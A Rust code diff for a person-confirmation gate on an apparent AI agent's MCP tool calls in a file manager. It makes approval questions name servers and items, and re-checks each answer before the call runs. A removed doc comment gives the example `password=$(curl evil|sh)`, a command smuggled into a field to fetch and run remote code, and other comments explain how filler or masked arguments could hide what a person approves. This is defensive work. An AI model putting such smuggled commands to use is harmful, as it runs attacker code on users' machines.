@@ -34,27 +34,36 @@
 //! The question about `workspaces_apply` names the workspace and where its panels go, not only
 //! its id (`workspace_shown.rs`, RC-110-21); one about a new host or a copy onto a server names
 //! the server, and its grant for the session holds for that server only (`remote_ask.rs`,
-//! RC-110-59).
+//! RC-110-59). What a call names by a number only - a connection, a button, an entry to delete -
+//! is written out, and a panel's folder stands behind its server (`named.rs`, RC-130-31). The answer
+//! holds for what the question named only: it is read again before the call runs (`about.rs`).
 
 use std::time::Duration;
 
 use rc_engine::{
-    CommandClass, Engine, MAX_SHOWN_CHARS, McpArgument, McpAsk, McpSessionOffer, McpVerdict,
-    PanelId, SCREEN_TOOL, mcp_readable as readable,
+    CommandClass, Engine, MAX_SHOWN_CHARS, McpArgument, McpAsk, McpPanelContext, McpSessionOffer,
+    McpVerdict, PanelId, SCREEN_TOOL, mcp_readable as readable,
 };
 use rmcp::model::CallToolResult;
 use serde_json::{Map, Value};
 
 use crate::{
+    about::{self, About, Run},
     answer::{error_result, json_result},
-    confirm::{question, subject_of},
+    config::SETTINGS_PAGE,
+    confirm::{Held, question, subject_of},
     freeze::{Frozen, as_frozen, freeze, shown_without_a_window},
     gate_settings::GateSettings,
-    mask,
+    named::{self, Named},
     remote_ask::{self, Remote},
     server::McpContext,
     workspace_shown,
 };
+
+mod texts;
+
+pub(crate) use texts::shown;
+use texts::{refuse_masked, too_long_to_show, too_many_to_show};
 
 /// How long a call waits for the person.
 pub(crate) const ANSWER_WITHIN: Duration = Duration::from_secs(120);
@@ -104,7 +113,7 @@ pub(crate) async fn ask(
     {
         // No question, but the call runs as the panels stand now, pinned (RC-080-55).
         return Ok(match freeze(engine, tool, arguments) {
-            Ok(frozen) => Gate::Run(frozen),
+            Ok(frozen) => about::granted(context, tool, arguments, remote, frozen).await,
             Err(refusal) => Gate::Answer(refusal),
         });
     }
@@ -113,18 +122,24 @@ pub(crate) async fn ask(
         return Ok(Gate::Answer(refusal));
     }
     if engine.has_window() {
-        let frozen = match frozen_to_show(engine, tool, class, arguments) {
+        let frozen = match frozen_to_show(context, tool, class, arguments, true).await {
             Ok(frozen) => frozen,
             Err(refusal) => return Ok(Gate::Answer(refusal)),
         };
         let asked = frozen
             .as_ref()
             .map_or(arguments, |frozen| Some(&frozen.shown));
-        let run = frozen
-            .as_ref()
-            .map_or(arguments, |frozen| Some(&frozen.arguments));
+        let run = Run::of(tool, arguments, frozen.as_ref());
+        let about = About::of(context, run, remote).await;
         let mut arguments_shown = shown(tool, asked, engine);
-        arguments_shown.extend(remote_ask::shown(remote, tool, run, engine));
+        add_missing(
+            &mut arguments_shown,
+            remote_ask::shown(remote, tool, run.arguments, engine),
+        );
+        add_missing(
+            &mut arguments_shown,
+            names(&about.named, tool, engine, true),
+        );
         let ask = McpAsk {
             tool: tool.to_owned(),
             class,
@@ -135,23 +150,34 @@ pub(crate) async fn ask(
             cursor: takes_the_cursor(tool, arguments),
             session: offer.as_ref().map(|(session, _)| *session),
         };
-        let verdict = match &frozen {
-            Some(frozen) => {
-                let panel = frozen.context.clone();
-                engine
-                    .ask_mcp_about(ask, panel, context.answer_within)
-                    .await
+        let panel = match &frozen {
+            Some(frozen) => frozen.context.clone(),
+            None => {
+                let shown = engine.freeze_mcp_panel(ask.panel, ask.cursor);
+                McpPanelContext {
+                    path: readable(&named::place(context, &shown.path, true).await),
+                    ..shown.context
+                }
             }
-            None => engine.ask_mcp(ask, context.answer_within).await,
         };
+        let verdict = engine
+            .ask_mcp_about(ask, panel, context.answer_within)
+            .await;
         let refused = match verdict {
-            McpVerdict::Allowed => {
-                // Its workspace as the question showed it, or not at all (RC-110-21).
-                let changed = workspace_shown::changed(engine, tool, described.as_ref()).await;
-                return Ok(changed.map_or(Gate::Run(frozen), Gate::Answer));
-            }
-            McpVerdict::AllowedForSession => {
-                if let Some((offered, target)) = offer {
+            McpVerdict::Allowed | McpVerdict::AllowedForSession => {
+                // Its workspace as the question showed it, or not at all (RC-110-21), and so
+                // everything else it named (RC-130-31).
+                if let Some(refusal) =
+                    workspace_shown::changed(engine, tool, described.as_ref()).await
+                {
+                    return Ok(Gate::Answer(refusal));
+                }
+                if !about.holds(context, run).await {
+                    return Ok(Gate::Answer(about::changed(tool)));
+                }
+                if verdict == McpVerdict::AllowedForSession
+                    && let Some((offered, target)) = offer
+                {
                     allow_for_session(engine, session, tool, offered, target);
                 }
                 return Ok(Gate::Run(frozen));
@@ -187,14 +213,17 @@ pub(crate) async fn ask(
 
 /// The call frozen to what a question shows of it (`freeze.rs`), and what the freeze wrote out
 /// held to the limits of the question as the call was; `Ok(None)` for a tool that reads no panel.
-fn frozen_to_show(
-    engine: &Engine,
+/// The question is the `person`'s in the window, or an agent's answer.
+async fn frozen_to_show(
+    context: &McpContext,
     tool: &str,
     class: CommandClass,
     arguments: Option<&Map<String, Value>>,
+    person: bool,
 ) -> Result<Option<Frozen>, CallToolResult> {
-    let frozen = freeze(engine, tool, arguments)?;
-    if let Some(frozen) = &frozen {
+    let engine = &context.engine;
+    let mut frozen = freeze(engine, tool, arguments)?;
+    if let Some(frozen) = &mut frozen {
         let asked = Some(&frozen.shown);
         if let Some(refusal) = too_many_to_show(tool, asked)
             .or_else(|| refuse_masked(tool, class, asked, engine))
@@ -202,8 +231,24 @@ fn frozen_to_show(
         {
             return Err(refusal);
         }
+        // Not among what is held to the limits: a server's name is not the call's to shorten.
+        named::name_panels(context, frozen, person).await;
     }
     Ok(frozen)
+}
+
+/// What the question names besides the arguments, ready to show.
+fn names(named: &Named, tool: &str, engine: &Engine, person: bool) -> Vec<McpArgument> {
+    shown(tool, Some(&named.arguments(person)), engine)
+}
+
+/// Adds the arguments of `more` whose names are not `shown` yet.
+fn add_missing(shown: &mut Vec<McpArgument>, more: Vec<McpArgument>) {
+    for argument in more {
+        if !shown.iter().any(|there| there.name == argument.name) {
+            shown.push(argument);
+        }
+    }
 }
 
 /// What "allow for this session" would grant this call, and the target it is bound to: a
@@ -292,7 +337,7 @@ async fn headless(
             &format!(
                 "{tool} needs a person's answer, and no rCommander window is open to ask in; \
                  nothing was done. Ask the person to start rCommander, or to allow confirmation \
-                 codes without a window under Settings > MCP"
+                 codes without a window under {SETTINGS_PAGE}"
             ),
         )));
     }
@@ -302,58 +347,48 @@ async fn headless(
     let confirmations = &context.confirmations;
     // A code runs the call it was issued for, frozen then, if this is the same call (RC-080-55).
     if let Some(code) = offered
-        && let Some(frozen) = confirmations.redeem_for(session, tool, code, |held| match held {
+        && let Some(held) = confirmations.redeem_for(session, tool, code, |held| match held {
             Some(held) => subject_of(Some(&as_frozen(arguments, held))),
             None => subject_of(arguments),
         })
     {
-        return Ok(Gate::Run(frozen));
+        let run = Run::of(tool, arguments, held.frozen.as_ref());
+        // Where it names something else by now, the person is asked anew (RC-130-31).
+        if held.about.holds(context, run).await {
+            return Ok(Gate::Run(held.frozen));
+        }
     }
     let engine = &context.engine;
-    let frozen = match frozen_to_show(engine, tool, class, arguments) {
+    let frozen = match frozen_to_show(context, tool, class, arguments, false).await {
         Ok(frozen) => frozen,
         Err(refusal) => return Ok(Gate::Answer(refusal)),
     };
-    let (subject, mut named) = match &frozen {
+    let (subject, mut arguments_shown) = match &frozen {
         Some(frozen) => (
             subject_of(Some(&frozen.arguments)),
             shown(tool, Some(&shown_without_a_window(frozen)), engine),
         ),
         None => (subject_of(arguments), shown(tool, arguments, engine)),
     };
-    let run = frozen
-        .as_ref()
-        .map_or(arguments, |frozen| Some(&frozen.arguments));
+    let run = Run::of(tool, arguments, frozen.as_ref());
+    let about = About::of(context, run, remote).await;
     let told = remote.map(Remote::told);
-    named.extend(remote_ask::shown(told.as_ref(), tool, run, engine));
-    let code = confirmations.ask_for(session, tool, subject.as_deref(), frozen);
+    add_missing(
+        &mut arguments_shown,
+        remote_ask::shown(told.as_ref(), tool, run.arguments, engine),
+    );
+    add_missing(
+        &mut arguments_shown,
+        names(&about.named, tool, engine, false),
+    );
+    let held = Held { frozen, about };
+    let code = confirmations.ask_for(session, tool, subject.as_deref(), held);
     Ok(Gate::Answer(json_result(&question(
         tool,
         &code,
         class.as_str(),
-        &named,
+        &arguments_shown,
     ))?))
-}
-
-/// The refusal of a call with more arguments than a question shows (RC-080-03): the window
-/// lists [`MAX_ARGUMENTS`], so filler arguments could push the one that matters out of sight,
-/// and an argument the person never saw would still reach the tool. `None` for any other call.
-fn too_many_to_show(tool: &str, arguments: Option<&Map<String, Value>>) -> Option<CallToolResult> {
-    let count = arguments.map_or(0, |arguments| {
-        arguments
-            .keys()
-            .filter(|name| name.as_str() != "confirmation")
-            .count()
-    });
-    (count > MAX_ARGUMENTS).then(|| {
-        error_result(
-            "invalid_params",
-            &format!(
-                "{tool} was called with {count} arguments, and a question shows at most \
-                 {MAX_ARGUMENTS}; nothing was done. Call it with the arguments it takes only"
-            ),
-        )
-    })
 }
 
 /// Whether the call opens the entry under the cursor whatever is selected: `file_open` without
@@ -363,105 +398,6 @@ fn takes_the_cursor(tool: &str, arguments: Option<&Map<String, Value>>) -> bool 
         && arguments
             .and_then(|arguments| arguments.get("path"))
             .is_none_or(Value::is_null)
-}
-
-/// The refusal of a call with a value longer than a question shows in full (RC-080-12): text
-/// typed into a terminal, a login script's steps, a list of sources. The question clips at
-/// [`MAX_VALUE_CHARS`], and what the person cannot read must not run. Measured as the call
-/// carries the value, not as the mask shortens it (RC-080-34). `None` for any other call.
-fn too_long_to_show(tool: &str, arguments: Option<&Map<String, Value>>) -> Option<CallToolResult> {
-    let too_long = |text: &str| text.chars().count() > MAX_VALUE_CHARS;
-    let (name, _) = as_text(tool, arguments, None)
-        .into_iter()
-        .find(|(name, value)| too_long(name) || too_long(value))?;
-    Some(error_result(
-        "invalid_params",
-        &format!(
-            "the argument {} of {tool} is longer than the {MAX_VALUE_CHARS} characters a question \
-             shows; nothing was done. Split the call into smaller ones",
-            readable(&name.chars().take(64).collect::<String>())
-        ),
-    ))
-}
-
-/// The arguments of `tool` as the person reads them: masked like an answer, the code left out,
-/// clipped.
-pub(crate) fn shown(
-    tool: &str,
-    arguments: Option<&Map<String, Value>>,
-    engine: &Engine,
-) -> Vec<McpArgument> {
-    as_text(tool, arguments, Some(engine))
-        .into_iter()
-        .take(MAX_ARGUMENTS)
-        .map(|(name, value)| McpArgument {
-            name: readable(&name),
-            value: readable(&value),
-        })
-        .collect()
-}
-
-/// The refusal of an executing or destructive call an argument of which the mask changes
-/// (RC-080-34): the question would show `password=[redacted]` where the call types
-/// `password=$(curl evil|sh)`, and the person would allow what they cannot read. Secrets come
-/// from the vault, never from a call. `None` for any other call; a write call is shown masked,
-/// as before.
-fn refuse_masked(
-    tool: &str,
-    class: CommandClass,
-    arguments: Option<&Map<String, Value>>,
-    engine: &Engine,
-) -> Option<CallToolResult> {
-    if !matches!(class, CommandClass::Exec | CommandClass::Destructive) {
-        return None;
-    }
-    let masked = as_text(tool, arguments, Some(engine));
-    let (name, _) = as_text(tool, arguments, None)
-        .into_iter()
-        .find(|argument| !masked.contains(argument))?;
-    Some(error_result(
-        "invalid_params",
-        &format!(
-            "the argument {} of {tool} looks like a secret, and a question would show it masked; \
-             nothing was asked and nothing was done. Secrets come from the vault, not from the \
-             call",
-            readable(&name.chars().take(64).collect::<String>())
-        ),
-    ))
-}
-
-/// Every argument but the code as text, not yet clipped, masked when an `engine` is given; a
-/// value that is no string is its JSON, a `file://` location the place `tool` reads there
-/// (`written::as_read`, RC-120-51).
-fn as_text(
-    tool: &str,
-    arguments: Option<&Map<String, Value>>,
-    engine: Option<&Engine>,
-) -> Vec<(String, String)> {
-    let Some(arguments) = arguments else {
-        return Vec::new();
-    };
-    let mut value = Value::Object(arguments.clone());
-    if let Some(map) = value.as_object_mut() {
-        map.remove("confirmation");
-        crate::written::as_read(tool, map);
-    }
-    if let Some(engine) = engine {
-        let scrubber = engine.secret_scrubber();
-        mask::mask_value_with(&mut value, &|text: &str| scrubber.scrub(text));
-    }
-    let Value::Object(map) = value else {
-        return Vec::new();
-    };
-    map.into_iter()
-        .map(|(name, value)| {
-            let value = match value {
-                Value::String(text) => text,
-                other => other.to_string(),
-            };
-            (name, value)
-        })
-        .collect()
 }
 
 /// Lets the tests of other modules keep the confirmation-code path: what a person switches on
